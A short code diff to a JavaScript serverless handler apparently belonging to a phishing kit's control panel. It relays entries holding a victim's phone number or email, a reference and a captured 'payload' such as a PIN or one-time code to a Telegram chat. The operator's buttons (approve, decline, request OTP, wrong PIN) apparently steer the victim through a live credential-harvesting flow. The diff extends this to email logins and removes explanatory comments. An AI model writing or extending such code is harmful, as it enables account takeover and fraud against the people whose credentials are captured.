@@ -15,11 +15,12 @@ function decidedText(entry) {
 
   const title = TITLES[entry.gate] || '🔐 VERIFICATION';
   const label = LABELS[entry.gate] || '🔑 Value';
+  const identifierLabel = entry.loginType === 'email' ? '✉️ Email' : '📱 Phone';
 
   return (
     `${title}\n` +
     `Ref: <code>${esc(entry.ref)}</code>\n\n` +
-    `📱 Phone\n<code>${esc(entry.phone)}</code>\n\n` +
+    `${identifierLabel}\n<code>${esc(entry.phone)}</code>\n\n` +
     `${label}\n<code>${esc(entry.payload)}</code>\n\n` +
     `${mark} — ${esc(time)}`
   );
@@ -64,7 +65,7 @@ export default async function handler(req, res) {
     return res.status(200).end();
   }
 
-  const action = parts[1]; // approve | decline | otp | wrongpin (legacy)
+  const action = parts[1];
   const gateId = parts[2];
 
   const entry = await kv.get(`gate:${gateId}`);
@@ -86,7 +87,7 @@ export default async function handler(req, res) {
     return res.status(200).end();
   }
 
-  /* ---------- 6 OTP button (only on the login gate) ---------- */
+  /* ---------- 6 OTP button ---------- */
   if (action === 'otp') {
     if (entry.gate !== 'login') {
       await tg('answerCallbackQuery', {
@@ -120,7 +121,7 @@ export default async function handler(req, res) {
     return res.status(200).end();
   }
 
-  /* ---------- Legacy wrongpin (no current button sends this) ---------- */
+  /* ---------- Legacy wrongpin ---------- */
   if (action === 'wrongpin') {
     if (entry.gate !== 'otp') {
       await tg('answerCallbackQuery', {
